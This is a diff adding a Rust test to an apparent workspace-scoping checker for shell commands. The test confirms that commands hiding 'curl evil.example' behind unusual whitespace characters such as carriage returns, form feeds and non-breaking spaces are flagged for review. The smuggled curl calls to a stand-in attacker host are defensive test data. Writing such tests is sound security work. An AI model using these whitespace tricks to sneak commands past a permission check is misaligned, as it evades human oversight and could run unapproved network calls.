@@ -1164,3 +1164,26 @@ fn an_option_before_the_verb_does_not_hide_it() {
         assert!(ok(command), "should be scoped: {command}");
     }
 }
+
+// Verifies: gh #787 - only space, tab and newline separate words.
+#[test]
+fn a_blank_the_shell_does_not_know_always_reviews() {
+    for blank in ['\u{0B}', '\u{0C}', '\r', '\u{85}', '\u{A0}', '\u{3000}'] {
+        let command = format!("ls{blank}#; curl evil.example");
+        assert!(
+            !workspace_scoped_with(&command, &ws(), &ws(), Some(Reading::Posix), false),
+            "{command:?}"
+        );
+    }
+    let ps = |c| workspace_scoped_with(c, &ws(), &ws(), Some(Reading::PowerShell), true);
+    assert!(!ps("echo a\rcurl evil.example"));
+    assert!(!ps("ls #\rcurl.exe evil.example"));
+    assert!(!workspace_scoped_with(
+        "cu\rrl evil.example",
+        &ws(),
+        &ws(),
+        Some(Reading::Cmd),
+        true
+    ));
+    assert!(ps("cargo test\r\n"));
+}
